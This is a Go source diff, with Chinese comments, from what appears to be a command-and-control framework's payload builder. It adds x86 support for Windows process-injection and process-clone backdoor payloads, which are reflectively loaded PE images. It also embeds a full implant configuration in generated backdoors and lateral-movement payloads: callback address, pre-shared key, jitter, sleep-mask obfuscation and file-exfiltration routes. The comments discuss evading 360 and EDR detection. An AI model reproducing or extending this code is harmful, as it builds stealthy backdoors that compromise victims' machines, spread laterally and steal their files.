@@ -40,10 +40,10 @@ const (
 	payloadTrojan = "trojan"
 	// payloadLateralLeaf 是横向链路叶子载荷（内嵌 link_id / link_key）。
 	payloadLateralLeaf = "lateral_leaf"
-	// payloadWindowsShellcode 是 Windows x64 注入载荷（windows/amd64 PE 映像的
-	// hex 文本）：master 的进程注入（0xB4）与进程克隆（0xA3）编排按这个菜单键
-	// 调用 GeneratePayload，产物同时写后门产物分区与常驻/中转分区；后门侧按
-	// PE 反射加载执行（Windows 7 可用）。
+	// payloadWindowsShellcode 是 Windows 注入载荷（windows/amd64 或 windows/386
+	// PE 映像的 hex 文本）：master 的进程注入（0xB4）与进程克隆（0xA3）编排按
+	// 这个菜单键调用 GeneratePayload，并按目标进程架构请求 amd64 或 386；产物
+	// 同时写后门产物分区与常驻/中转分区；后门侧按 PE 反射加载执行（Windows 7 可用）。
 	payloadWindowsShellcode = "windows_shellcode"
 )
 
@@ -123,10 +123,14 @@ func (b *payloadBuilder) buildStagerPayload(ctx context.Context) (*stagedPayload
 	if strings.TrimSpace(b.cfg.TargetGoBin) != "" {
 		compileOptions = append(compileOptions, compileWin7)
 	}
-	built, err := b.compile(ctx, "windows", "amd64", compileOptions, &leafConfig{
+	leaf, err := buildLeafConfig(leafConfig{
 		PSK:          b.psk,
 		ListenerAddr: b.listenerAddr,
-	})
+	}, "", false)
+	if err != nil {
+		return nil, err
+	}
+	built, err := b.compile(ctx, "windows", "amd64", compileOptions, leaf)
 	if err != nil {
 		return nil, err
 	}
@@ -209,21 +213,32 @@ func (s *service) GetBuilderMenu(ctx context.Context, req *pb.BuilderMenuReq) (*
 	return &pb.BuilderMenuRsp{Ok: true, Menu: menu}, nil
 }
 
+// shellcodeArchSupported 判断目标平台是否支持注入/克隆载荷（windows_shellcode）。
+//
+// 0xB4/0xA3 面向 Windows 进程：x64 目标（amd64，PE32+）与 x86 目标（386，PE32）
+// 都可生成；arm64 与 Linux 等其它目标保持禁用（菜单置灰 + 可读原因，不产出载荷）。
+func shellcodeArchSupported(targetOS, targetArch string) bool {
+	if targetOS != "windows" {
+		return false
+	}
+	return targetArch == "amd64" || targetArch == "386"
+}
+
 // menu 组装五段式菜单。
 func (b *payloadBuilder) menu(targetOS, targetArch string) (*pb.BuilderMenu, error) {
 	available, reason := b.available()
-	// 注入/克隆载荷只有 Windows x64 目标可用（0xB4/0xA3 是 Windows x64 专用
-	// 任务；Linux 后门明确回报不支持）。菜单按请求的目标平台动态置灰，
-	// 让 master 侧看到的是「当前不可用 + 原因」，而不是点下去必然失败。
+	// 注入/克隆载荷在 Windows x64/x86 目标上可用（0xB4/0xA3 面向 Windows 进程；
+	// Linux 与 arm64 明确回报不支持）。菜单按请求的目标平台动态置灰，让 master
+	// 侧看到的是「当前不可用 + 原因」，而不是点下去必然失败。
 	shellcodeOption := &pb.BuilderOption{
 		Value: payloadWindowsShellcode,
 		Label: "Windows 注入载荷（注入/克隆）",
-		Help: "windows/amd64 可执行映像（hex 文本），供 master 的进程注入（0xB4）与进程克隆（0xA3）编排使用；" +
+		Help: "windows/amd64 或 windows/386 可执行映像（hex 文本），供 master 的进程注入（0xB4）与进程克隆（0xA3）编排按目标进程架构选用；" +
 			"后门侧按 PE 反射加载注入目标进程（Windows 7 可用）。同一次生成会同时推送到后门产物分区与常驻/中转分区。",
-		Enabled: targetOS == "windows" && targetArch == "amd64",
+		Enabled: shellcodeArchSupported(targetOS, targetArch),
 	}
 	if !shellcodeOption.Enabled {
-		shellcodeOption.DisabledReason = "仅支持 windows/amd64 目标（进程注入与克隆是 Windows x64 专用能力）"
+		shellcodeOption.DisabledReason = "仅支持 windows/amd64 与 windows/386 目标（进程注入与克隆面向 Windows x64/x86 进程；arm64 与其它系统暂不支持）"
 	}
 	// 默认 GUI 子系统已经隐藏控制台窗口；console 选项只给调试用（会露出黑窗，
 	// 且更容易被 360/EDR 的行为检测命中，不建议在目标机上使用）。
@@ -347,7 +362,6 @@ func (s *service) GeneratePayload(ctx context.Context, req *pb.GeneratePayloadRe
 		return rsp, nil
 	}
 
-	leaf := &leafConfig{PSK: s.builder.psk, ListenerAddr: s.builder.listenerAddr}
 	switch payload {
 	case payloadLateralLeaf:
 		// 手工生成叶子载荷：链路参数由操作员在特殊参数里给——本节点不支持，
@@ -355,8 +369,9 @@ func (s *service) GeneratePayload(ctx context.Context, req *pb.GeneratePayloadRe
 		rsp.Message = "横向叶子载荷必须经创建链路生成（内嵌 per-link link_key），不支持直接生成"
 		return rsp, nil
 	case payloadWindowsShellcode:
-		// 注入/克隆载荷：编译 windows/amd64 后门 → 把整份 PE 映像转成 hex 文本 →
-		// 同时写入后门产物分区与常驻/中转分区（详见 generateWindowsShellcode）。
+		// 注入/克隆载荷：按目标架构（amd64/386）编译 windows 后门 → 把整份 PE
+		// 映像转成 hex 文本 → 同时写入后门产物分区与常驻/中转分区（详见
+		// generateWindowsShellcode）。
 		return s.generateWindowsShellcode(ctx, req, rsp)
 	case payloadTrojan:
 	default:
@@ -364,6 +379,17 @@ func (s *service) GeneratePayload(ctx context.Context, req *pb.GeneratePayloadRe
 		return rsp, nil
 	}
 
+	// 常规后门也注入完整配置：0xA8 插件取件与 0xA5/0xA6 文件面依赖 file_node
+	// 路由，缺了它们生成物虽然能上线，但插件/文件功能全部不可用；缺路由时
+	// 直接拒绝，避免再产出“功能残缺”的载荷。
+	leaf, err := buildLeafConfig(leafConfig{
+		PSK:          s.builder.psk,
+		ListenerAddr: s.builder.listenerAddr,
+	}, req.GetFileMetaJson(), true)
+	if err != nil {
+		rsp.Message = err.Error()
+		return rsp, nil
+	}
 	built, err := s.builder.compile(ctx, targetOS, targetArch, req.GetCompileOptions(), leaf)
 	if err != nil {
 		rsp.Message = err.Error()
@@ -386,7 +412,11 @@ func (s *service) GeneratePayload(ctx context.Context, req *pb.GeneratePayloadRe
 	return rsp, nil
 }
 
-// generateWindowsShellcode 生成注入/克隆用的 windows/amd64 载荷并推到文件节点。
+// generateWindowsShellcode 生成注入/克隆用的 windows/amd64 或 windows/386 载荷并推到文件节点。
+//
+// 目标架构由 req.arch 决定：amd64 → PE32+（x64 进程），386 → PE32（x86 进程，
+// 含 64 位系统上 WOW64 运行的 32 位目标）；实际编译与元数据架构段都跟随
+// targetArch（不能硬编码 amd64）。
 //
 // 与平台内置监听器的产物语义一致（internal/httpworker/rpcserver/payload.go）：
 //   - 产物先写后门产物分区（trojan 凭据）：登记元数据，操作员据此溯源
@@ -401,8 +431,8 @@ func (s *service) GeneratePayload(ctx context.Context, req *pb.GeneratePayloadRe
 func (s *service) generateWindowsShellcode(ctx context.Context, req *pb.GeneratePayloadReq, rsp *pb.GeneratePayloadRsp) (*pb.GeneratePayloadRsp, error) {
 	targetOS := strings.TrimSpace(req.GetOs())
 	targetArch := strings.TrimSpace(req.GetArch())
-	if targetOS != "windows" || targetArch != "amd64" {
-		rsp.Message = "进程注入/克隆载荷仅支持 windows/amd64 目标"
+	if !shellcodeArchSupported(targetOS, targetArch) {
+		rsp.Message = "进程注入/克隆载荷仅支持 windows/amd64 与 windows/386 目标"
 		return rsp, nil
 	}
 	if strings.TrimSpace(s.builder.listenerAddr) == "" {
@@ -422,10 +452,14 @@ func (s *service) generateWindowsShellcode(ctx context.Context, req *pb.Generate
 		rsp.Message = err.Error()
 		return rsp, nil
 	}
-	leaf := &leafConfig{
+	leaf, err := buildLeafConfig(leafConfig{
 		PSK:          s.builder.psk,
 		ListenerAddr: s.builder.listenerAddr,
 		BeaconID:     beaconID,
+	}, req.GetFileMetaJson(), true)
+	if err != nil {
+		rsp.Message = err.Error()
+		return rsp, nil
 	}
 	built, err := s.builder.compile(ctx, targetOS, targetArch, req.GetCompileOptions(), leaf)
 	if err != nil {
@@ -441,7 +475,8 @@ func (s *service) generateWindowsShellcode(ctx context.Context, req *pb.Generate
 	}
 	// 元数据第三段是载荷标识：平台口径为 operator|arch|payload_salt，这里用
 	// 本次构建独立的 beacon_id 充当身份标识（它决定注入实例在台账里的主机身份）。
-	extra := strings.TrimSpace(req.GetOperator()) + "|amd64|" + beaconID
+	// 架构段必须是实际目标架构（386 载荷不能标成 amd64）。
+	extra := shellcodeMetaExtra(req.GetOperator(), targetArch, beaconID)
 	trojanKey, err := s.builder.pushArtifactData(ctx, grants, req.GetFileMetaJson(),
 		grants.GetTrojanCredential(), sc.filename, sc.data, extra)
 	if err != nil {
@@ -464,6 +499,14 @@ func (s *service) generateWindowsShellcode(ctx context.Context, req *pb.Generate
 	rsp.Sha256 = sc.sha256
 	rsp.ArtifactRole = payloadWindowsShellcode
 	return rsp, nil
+}
+
+// shellcodeMetaExtra 组装注入载荷推送元数据（平台口径：operator|arch|payload_salt）。
+//
+// 第二段是实际目标架构（amd64 / 386）：文件节点按它登记产物架构，master 也据此
+// 对账；写成硬编码 amd64 会让 386 载荷的元数据与产物不符。
+func shellcodeMetaExtra(operator, targetArch, beaconID string) string {
+	return strings.TrimSpace(operator) + "|" + targetArch + "|" + beaconID
 }
 
 // menuHasOption 判断段里是否有该 value 的**可用**选项。
@@ -502,10 +545,16 @@ func hasCompileOption(options []string, want string) bool {
 	return false
 }
 
-// leafConfig 是编译进横向叶子载荷的配置（beacon.json 的等价物）。
+// leafConfig 是编译进生成载荷的配置（beacon.json 的等价物）。
 //
 // 字段名与形状必须与后门模块的 config 结构逐字一致：载荷里带的是 base64 的
 // JSON，后门启动时按同一套键名解析。
+//
+// 为什么必须完整：嵌入配置**完全替代**旁置 beacon.json（见 beacon-tcp/config.go
+// 的 loadConfig）。早期这里只注入回连地址/PSK/链路参数，生成物虽然能上线，
+// 但 0xA8 插件取件与 0xA5/0xA6 文件面会因为缺 file_node 路由直接报“未配置
+// 插件拉取路由”；jitter 也会退化成 0（固定 5 秒轮询）。因此这里补全与手工
+// beacon.json 等价的字段，并由 buildLeafConfig 统一补默认值、注入文件节点路由。
 type leafConfig struct {
 	// ListenerAddr 是后门回连的监听器数据面地址（host:port）。
 	//
@@ -521,8 +570,110 @@ type leafConfig struct {
 	// 出来的实例既不会新增主机记录、也拿不到自己的任务队列（平台内置实现用
 	// 构建级 BeaconSalt 达到同样效果）。
 	BeaconID string `json:"beacon_id,omitempty"`
+	// SleepSeconds 是心跳/轮询间隔（秒）。
+	SleepSeconds int `json:"sleep_seconds,omitempty"`
+	// JitterPercent 是心跳抖动百分比（0-90）。
+	JitterPercent int `json:"jitter_percent,omitempty"`
+	// DisableSleepMask 关闭睡眠混淆（Windows x64 默认开启）。
+	DisableSleepMask bool `json:"disable_sleep_mask,omitempty"`
+	// SleepMaskHeap 是睡眠混淆的堆加密模式：auto / full / needles / off。
+	SleepMaskHeap string `json:"sleep_mask_heap,omitempty"`
+	// StartupDelaySeconds 是首次回连前的随机延迟基数（秒）。
+	StartupDelaySeconds int `json:"startup_delay_seconds,omitempty"`
+	// Remark 是随上线信息上报的初始备注。
+	Remark string `json:"remark,omitempty"`
+	// FileNode 是 0xA8 插件取件 / 0xA5 文件投递 / 0xA6 文件回传所需的
+	// 文件节点路由。任务内容只带地址与一次性凭据，路由属于后门部署配置。
+	FileNode leafFileNodeConfig `json:"file_node,omitempty"`
 	// Lateral 是横向链路参数。
 	Lateral leafLateralConfig `json:"lateral"`
+}
+
+// leafFileNodeConfig 是生成载荷里内嵌的文件节点路由。
+//
+// 下标与 SDK routes 包一致：plugin_route=RAPI[1]（插件取件；0xA5 也共用这条
+// WS 拉取路由），push_route=RAPI[2]（0xA6 回传）。0xA3/0xB4 的一次性 payload
+// 拉取路由由任务第 2 段给出，不写入编译期配置。
+type leafFileNodeConfig struct {
+	// PluginRoute 是插件拉取路由（RAPI[1]）。
+	PluginRoute string `json:"plugin_route,omitempty"`
+	// PushRoute 是文件回传路由（RAPI[2]）。
+	PushRoute string `json:"push_route,omitempty"`
+}
+
+// 生成载荷的配置默认值：与手工 `-init` 生成的 beacon.json 对齐。
+//
+// 这些值以前只存在于后门运行期缺省逻辑里：jitter 在 applyDefaults 中缺省为
+// 0，导致生成载荷固定 5 秒轮询。统一在这里写入编译期配置，生成物与手工
+// 配置行为一致。
+const (
+	builderDefaultSleepSeconds        = 5
+	builderDefaultJitterPercent       = 20
+	builderDefaultStartupDelaySeconds = 2
+	builderDefaultSleepMaskHeap       = "auto"
+)
+
+// buildLeafConfig 组装要注入后门的完整配置：补运行默认值，并从文件节点
+// meta_json 提取 file_node 路由。
+//
+// requireFileRoutes 为 true 时，缺路由（或 meta_json 非法）直接报错：0xA8 /
+// 0xA5 / 0xA6 都依赖它，生成一个“能上线但插件/文件面不可用”的载荷比生成失败
+// 更难排查（用户已实际踩到“未配置插件拉取路由”）。只有不接文件面的投放路径
+// （stager）才允许无路由。
+func buildLeafConfig(base leafConfig, fileMetaJSON string, requireFileRoutes bool) (*leafConfig, error) {
+	cfg := base
+	if cfg.SleepSeconds <= 0 {
+		cfg.SleepSeconds = builderDefaultSleepSeconds
+	}
+	if cfg.JitterPercent <= 0 {
+		cfg.JitterPercent = builderDefaultJitterPercent
+	}
+	if cfg.StartupDelaySeconds <= 0 {
+		cfg.StartupDelaySeconds = builderDefaultStartupDelaySeconds
+	}
+	if strings.TrimSpace(cfg.SleepMaskHeap) == "" {
+		cfg.SleepMaskHeap = builderDefaultSleepMaskHeap
+	}
+	raw := strings.TrimSpace(fileMetaJSON)
+	if raw == "" {
+		if requireFileRoutes && (strings.TrimSpace(cfg.FileNode.PluginRoute) == "" ||
+			strings.TrimSpace(cfg.FileNode.PushRoute) == "") {
+			return nil, errors.New("缺少文件节点路由（file_meta_json）：无法写入插件/文件面所需的 file_node 配置")
+		}
+		return &cfg, nil
+	}
+	fn, err := fileNodeConfigFromMeta(raw)
+	if err != nil {
+		return nil, err
+	}
+	cfg.FileNode = fn
+	return &cfg, nil
+}
+
+// fileNodeConfigFromMeta 从文件节点 meta_json 的 routes 数组提取后门需要的
+// 两条数据面路由。
+//
+// 路由数组下标是平台契约（SDK routes 包）：1=插件拉取、2=文件回传；不能拿
+// 拉取路由顶替推送路由（文件节点按槽位挂不同 handler）。
+func fileNodeConfigFromMeta(raw string) (leafFileNodeConfig, error) {
+	var meta workersdk.FileMeta
+	if err := json.Unmarshal([]byte(raw), &meta); err != nil {
+		return leafFileNodeConfig{}, fmt.Errorf("文件节点 meta_json 非法：%w", err)
+	}
+	if len(meta.Routes) <= routes.IdxPush {
+		return leafFileNodeConfig{}, fmt.Errorf(
+			"文件节点数据面路由不足（%d 条，至少需要 %d 条）：无法写入 file_node 配置",
+			len(meta.Routes), routes.IdxPush+1)
+	}
+	pluginRoute := strings.TrimSpace(meta.Routes[routes.IdxPluginPull])
+	pushRoute := strings.TrimSpace(meta.Routes[routes.IdxPush])
+	if pluginRoute == "" {
+		return leafFileNodeConfig{}, errors.New("文件节点 meta_json 缺少插件拉取路由（routes[1]）")
+	}
+	if pushRoute == "" {
+		return leafFileNodeConfig{}, errors.New("文件节点 meta_json 缺少文件回传路由（routes[2]）")
+	}
+	return leafFileNodeConfig{PluginRoute: pluginRoute, PushRoute: pushRoute}, nil
 }
 
 // leafLateralConfig 是叶子载荷里的横向链路段。
@@ -548,7 +699,7 @@ func (b *payloadBuilder) buildLeaf(ctx context.Context, req *pb.CreateLateralLin
 	if targetArch == "" {
 		targetArch = "amd64"
 	}
-	leaf := &leafConfig{
+	leaf, err := buildLeafConfig(leafConfig{
 		PSK: b.psk,
 		Lateral: leafLateralConfig{
 			Role:      "leaf",
@@ -558,6 +709,9 @@ func (b *payloadBuilder) buildLeaf(ctx context.Context, req *pb.CreateLateralLin
 			Direction: strings.TrimSpace(req.GetDirection()),
 			Address:   leafAddr,
 		},
+	}, req.GetFileMetaJson(), true)
+	if err != nil {
+		return artifact{}, err
 	}
 	built, err := b.compile(ctx, targetOS, targetArch, nil, leaf)
 	if err != nil {
